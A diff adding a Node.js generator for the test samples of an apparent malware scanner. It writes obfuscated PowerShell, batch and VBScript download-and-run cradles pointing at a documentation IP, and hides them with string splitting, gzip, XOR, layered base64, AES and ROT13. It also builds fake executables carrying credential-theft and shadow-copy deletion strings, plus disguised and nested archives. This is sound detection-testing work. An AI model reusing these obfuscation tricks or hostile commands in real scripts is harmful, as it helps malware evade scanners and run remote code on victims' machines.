@@ -1,0 +1,172 @@
+// Regenerates the samples that are encoded by machine: node harness/generate.js
+// All harmless: every address is 203.0.113.7, which is reserved for documentation and goes nowhere.
+const fs = require('fs'), path = require('path'), zlib = require('zlib');
+const write = (name, text) => fs.writeFileSync(path.join(__dirname, name + '.sample'), text);
+const fetchAndRun = page => `IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/${page}')`;
+const base64 = (text, encoding) => Buffer.from(text, encoding).toString('base64');
+
+write('malware/joined.ps1', `# Cuts every telling word into pieces: joined strings, the format operator and stray backticks.
+$a = 'Net.We'; $b = 'bClient'
+$c = New-O\`bje\`ct ($a + $b)
+$m = ("{2}{0}{1}" -f 'load', 'String', 'Down')
+&('I'+'E'+'X') $c.$m.Invoke(('ht'+'tp://203.0.113.7/j'))
+`);
+
+write('malware/gzip.ps1', `# The real script is compressed, then written as base64 text.
+$s = New-Object IO.MemoryStream(,[Convert]::FromBase64String('${zlib.gzipSync(fetchAndRun('gz')).toString('base64')}'))
+&($ShellId[1]+$ShellId[13]+'x') (New-Object IO.StreamReader(New-Object IO.Compression.GzipStream($s, [IO.Compression.CompressionMode]::Decompress))).ReadToEnd()
+`);
+
+write('malware/xor.ps1', `# The real script is a list of numbers, each scrambled with the same key.
+$n = ${[...fetchAndRun('x')].map(c => c.charCodeAt(0) ^ 53).join(',')}
+$t = -join ($n | % { [char]($_ -bxor 53) })
+. ($env:ComSpec[4,24,25] -join '') $t
+`);
+
+const inner = `$x = '${base64(fetchAndRun('l'))}'
+. ('ie'+'x') ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($x)))`;
+write('malware/layers.bat', `@echo off\r
+rem Two layers of base64 behind the shortest form of the option.\r
+pow^ers^hell -nop -w hidden -e ${base64(inner, 'utf16le')}\r
+`);
+
+write('malware/codes.vbs', `' Builds both the object name and the command from character codes and reversed text.\r
+Dim n, c\r
+n = Chr(87) & Chr(80+3) & "cript." & StrReverse("llehS")\r
+c = "pow" & "ers"\r
+c = c & Replace("h#ll -w hidd#n", "#", "e") & Chr(&H20) & "http://203.0.113.7/v"\r
+CreateObject(n).Run c, 0\r
+`);
+
+const vbs = 'CreateObject("WScript.Shell").Run "powershell -w hidden http://203.0.113.7/s", 0';
+write('malware/shifted.vbs', `' Every character is moved up by 7 and the result is run as code.\r
+d = Split("${[...vbs].map(c => c.charCodeAt(0) + 7).join('!')}", "!")\r
+For Each x In d\r
+  s = s & Chr(x - 7)\r
+Next\r
+Execute s\r
+`);
+
+write('clean/admin.ps1', `# Ordinary admin script: joined paths, formatted messages, an encoded settings file and a certificate.
+$log = $env:TEMP + '\\' + 'backup' + '.log'
+$msg = "{0} files copied to {1}" -f 12, 'D:\\Backup'
+$settings = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('${base64('{"server":"files.example.com","retries":3,"folders":["Documents","Pictures"]}')}')) | ConvertFrom-Json
+$cert = '${require('crypto').createHash('sha512').update('not a real certificate').digest('base64')}'
+$ports = 80,443,8080,8443,3389,5985,5986,22
+Get-ChildItem C:\\Data | Copy-Item -Destination 'D:\\Backup'
+Add-Content $log $msg
+`);
+
+write('clean/inventory.vbs', `' Ordinary admin script: lists disks and shows a message with line breaks.\r
+Set wmi = GetObject("winmgmts:\\\\.\\root\\cimv2")\r
+text = "Disks:" & Chr(13) & Chr(10)\r
+For Each d In wmi.ExecQuery("SELECT * FROM Win32_LogicalDisk")\r
+  text = text & d.DeviceID & " " & Int(d.FreeSpace / 1073741824) & " GB free" & vbCrLf\r
+Next\r
+WScript.Echo text\r
+`);
+
+// ---------- programs ----------
+// Real headers, but processor type 0 and no working code, so Windows can't start them.
+const crypto = require('crypto');
+const noise = (seed, size) => Buffer.concat(Array.from({ length: Math.ceil(size / 64) }, (_, i) => crypto.createHash('sha512').update(seed + i).digest())).subarray(0, size);
+const code = Buffer.alloc(8192, 'push pop call ret ');
+function program(sections, after = Buffer.alloc(0)) {
+  const head = Buffer.alloc(1024);
+  head.write('MZ');
+  head.writeUInt32LE(0x80, 0x3c);
+  head.write('PE', 0x80);
+  head.writeUInt16LE(sections.length, 0x86);
+  head.writeUInt16LE(240, 0x94); // size of the optional header
+  head.writeUInt16LE(0x20b, 0x98); // 64-bit
+  let start = head.length;
+  sections.forEach(([name, body, runs], i) => {
+    const at = 0x98 + 240 + i * 40;
+    head.write(name, at);
+    head.writeUInt32LE(body.length, at + 16);
+    head.writeUInt32LE(start, at + 20);
+    head.writeUInt32LE(runs ? 0x60000020 : 0x40000040, at + 36);
+    start += body.length;
+  });
+  return Buffer.concat([head, ...sections.map(s => s[1]), after]);
+}
+const words = (...list) => Buffer.from(list.join('\0') + '\0');
+const wide = (...list) => Buffer.from(list.join('\0') + '\0', 'utf16le');
+
+write('clean/tool.exe', program([['.text', code, true], ['.rdata', words('GetProcAddress', 'VirtualProtect', 'IsDebuggerPresent', 'https://example.com/help')]]));
+write('clean/setup.exe', program([['.text', code, true], ['.rdata', words('Software\\Microsoft\\Windows\\CurrentVersion\\Run', 'RegSetValueExW')]], noise('installer data', 60000)));
+write('suspicious/packed.exe', program([['.text', noise('packed', 20000), true], ['.rdata', words('LoadLibraryA', 'GetProcAddress')]]));
+write('malware/grabber.exe', program([['.text', code, true], ['.rdata', wide('\\Google\\Chrome\\User Data\\', 'Default\\Login Data', 'https://discord.com/api/webhooks/0/x')], ['.idata', words('CryptUnprotectData')]]));
+write('malware/injector.exe', program([['UPX1', noise('upx', 20000), true], ['.rdata', words('VirtualAllocEx', 'WriteProcessMemory', 'CreateRemoteThread')]]));
+write('malware/locker.exe', program([['.text', code, true], ['.rdata', wide('cmd.exe /c vssadmin.exe Delete Shadows /all /quiet', 'All your files have been encrypted')]]));
+const listed = program([['.text', code, true], ['.rdata', words('nothing special, only its hash is known')]]);
+write('malware/listed.exe', listed);
+fs.writeFileSync(path.join(__dirname, 'known-bad.txt'), `# A stand-in for a list of malware hashes; only harness samples are in it.\n${crypto.createHash('sha256').update(listed).digest('hex')}\n`);
+
+// ---------- ZIP files ----------
+function zip(files, { locked = false } = {}) {
+  const parts = [], list = [];
+  let at = 0;
+  for (const [name, body] of files) {
+    const data = Buffer.from(body), packed = locked ? noise(name, data.length) : zlib.deflateRawSync(data), label = Buffer.from(name);
+    const shared = Buffer.alloc(26);
+    shared.writeUInt16LE(20, 0);
+    shared.writeUInt16LE(0x800 | (locked ? 1 : 0), 2); // names are UTF-8; locked
+    shared.writeUInt16LE(8, 4);
+    shared.writeUInt32LE(zlib.crc32(data), 10);
+    shared.writeUInt32LE(packed.length, 14);
+    shared.writeUInt32LE(data.length, 18);
+    shared.writeUInt16LE(label.length, 22);
+    const tail = Buffer.alloc(14);
+    tail.writeUInt32LE(at, 10);
+    list.push(Buffer.from('PK\x01\x02\x14\0', 'latin1'), shared, tail, label);
+    const entry = Buffer.concat([Buffer.from('PK\x03\x04'), shared, label, packed]);
+    parts.push(entry);
+    at += entry.length;
+  }
+  const directory = Buffer.concat(list), end = Buffer.alloc(22);
+  end.write('PK\x05\x06');
+  end.writeUInt16LE(files.length, 8);
+  end.writeUInt16LE(files.length, 10);
+  end.writeUInt32LE(directory.length, 12);
+  end.writeUInt32LE(at, 16);
+  return Buffer.concat([...parts, directory, end]);
+}
+const sample = name => fs.readFileSync(path.join(__dirname, name + '.sample'));
+
+write('clean/project.zip', zip([['site/app.js', sample('clean/app.js')], ['site/lib/weblib.js', sample('clean/weblib.js')], ['tools/tool.exe', sample('clean/tool.exe')], ['photo.jpg', sample('clean/photo.jpg')], ['README.md', 'An ordinary project.']]));
+write('clean/private.zip', zip([['tax/2025.pdf', 'locked, but only documents and pictures inside'], ['logo.svg', '<svg/>']], { locked: true }));
+write('clean/manual.html', '<h1>Memory functions</h1><p>On Windows, memory comes from VirtualAlloc. Use unescape() to decode the %41 form. Tested in VMware.</p>\n');
+write('suspicious/locked.zip', zip([['Invoice 1042.exe', sample('clean/tool.exe')]], { locked: true }));
+write('malware/photos.zip', zip([['album/beach.jpg', sample('clean/photo.jpg')], ['album/more/sunset.jpg', sample('malware/holiday.jpg')]]));
+write('malware/nested.zip', zip([['readme.txt', 'see inner'], ['inner.zip', zip([['a/b.txt', 'x'], ['a/setup.exe', sample('malware/grabber.exe')]])]]));
+write('evasive/delivery.zip', zip([['Delivery details.js', sample('evasive/update.js')]]));
+
+// ---------- ciphers ----------
+{
+  const key = noise('key', 32), start = noise('start', 16), cipher = crypto.createCipheriv('aes-256-cbc', key, start);
+  const body = Buffer.concat([cipher.update(zlib.gzipSync(fetchAndRun('aes'))), cipher.final()]);
+  write('malware/aes.ps1', `# The real script is encrypted with AES. The key has to be in here too, or it could not run.
+$aes = [Security.Cryptography.Aes]::Create()
+$aes.Key = [Convert]::FromBase64String('${key.toString('base64')}')
+$aes.IV = [Convert]::FromBase64String('${start.toString('base64')}')
+$data = [Convert]::FromBase64String('${body.toString('base64')}')
+$plain = $aes.CreateDecryptor().TransformFinalBlock($data, 0, $data.Length)
+`);
+  const rot13 = s => s.replace(/[a-z]/gi, c => String.fromCharCode(c.charCodeAt(0) + (c.toLowerCase() < 'n' ? 13 : -13)));
+  write('malware/rot.ps1', `# Every letter is moved 13 places along the alphabet.
+$t = '${rot13("IEX (New-Object Net.WebClient).DownloadString(http://203.0.113.7/r)")}'
+$s = -join ($t.ToCharArray() | % { if ($_ -match '[a-z]') { [char](((([int][char]$_ -bor 32) - 97 + 13) % 26) + 97) } else { $_ } })
+iex $s
+`);
+}
+
+write('malware/Report 2026.pdf', sample('malware/injector.exe')); // a program that only calls itself a PDF
+const office = (kind, part, text) => zip([['[Content_Types].xml', '<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"/>'], ['_rels/.rels', '<Relationships/>'], [part, text]]);
+write('clean/letter.docx', office('word', 'word/document.xml', '<w:document><w:t>How to use PowerShell safely</w:t></w:document>'));
+write('clean/budget.xlsx', office('excel', 'xl/workbook.xml', '<workbook><sheet name="Login data"/></workbook>'));
+write('clean/paper.pdf', '%PDF-1.7\n1 0 obj << /Type /Catalog >> endobj\n%%EOF\n');
+
+let doll = zip([['setup.exe', sample('malware/grabber.exe')]]);
+for (const name of ['d', 'c', 'b', 'a']) doll = zip([[name + '.zip', doll]]);
+write('suspicious/matryoshka.zip', doll); // five deep, past where fangscan stops opening
